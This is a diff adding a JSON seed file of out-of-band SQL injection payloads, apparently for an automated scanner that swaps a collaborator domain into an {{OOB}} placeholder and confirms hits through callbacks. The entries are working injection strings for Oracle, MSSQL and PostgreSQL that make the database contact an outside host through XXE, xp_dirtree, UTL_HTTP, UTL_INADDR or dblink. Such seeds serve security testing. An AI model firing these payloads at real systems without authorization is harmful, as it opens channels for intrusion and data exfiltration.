@@ -1,0 +1,13 @@
+{
+  "technique": "oob",
+  "schemaVersion": "sqli-seed-v1",
+  "note": "OUT-OF-BAND seeds: the template contains {{OOB}} for the controller to replace with a Collaborator domain. Confirmed by OutOfBandOracle via callback, NOT via the response. Avoids load_file/outfile/xp_cmdshell (blocked by ScopeSafetyGuard).",
+  "seeds": [
+    { "id": "oob-oracle-xxe-extractvalue", "dbms": "oracle", "template": "'||(SELECT EXTRACTVALUE(xmltype('<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM \"http://{{OOB}}/\"> %remote;]>'),'/l') FROM dual)||'", "note": "Oracle XXE via EXTRACTVALUE+xmltype: forces the XML parser to fetch an external entity -> HTTP/DNS callback. Use when UTL_HTTP/UTL_INADDR are blocked by ACL (default on newer Oracle). Standard PortSwigger/sqlmap payload." },
+    { "id": "oob-mssql-xpdirtree", "dbms": "mssql", "template": "'; exec master..xp_dirtree '\\\\{{OOB}}\\a'-- -", "note": "SMB/DNS lookup of a UNC path" },
+    { "id": "oob-oracle-utlhttp", "dbms": "oracle", "template": "' || (SELECT UTL_HTTP.REQUEST('http://{{OOB}}/') FROM dual)-- -", "note": "HTTP callback" },
+    { "id": "oob-oracle-utlinaddr", "dbms": "oracle", "template": "' || (SELECT UTL_INADDR.GET_HOST_ADDRESS('{{OOB}}') FROM dual)-- -", "note": "DNS lookup" },
+    { "id": "oob-pgsql-dblink", "dbms": "postgresql", "template": "'; SELECT dblink_connect('host={{OOB}} user=a dbname=a')-- -", "note": "DNS via dblink (if the extension is enabled)" },
+    { "id": "oob-mysql-schema", "dbms": "mysql", "template": "' AND (SELECT 1 FROM (SELECT host FROM mysql.user WHERE host LIKE '%{{OOB}}%')x)-- -", "note": "inert probe; real OOB needs LOAD_FILE/UNC (may be blocked by the guard)" }
+  ]
+}
